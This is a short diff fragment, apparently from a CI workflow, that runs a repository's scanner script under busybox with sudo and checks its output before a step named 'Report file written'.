+            out="$(sudo env PATH="$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off --no-report)"
             check "$out" busybox
           fi
       - name: Report file written
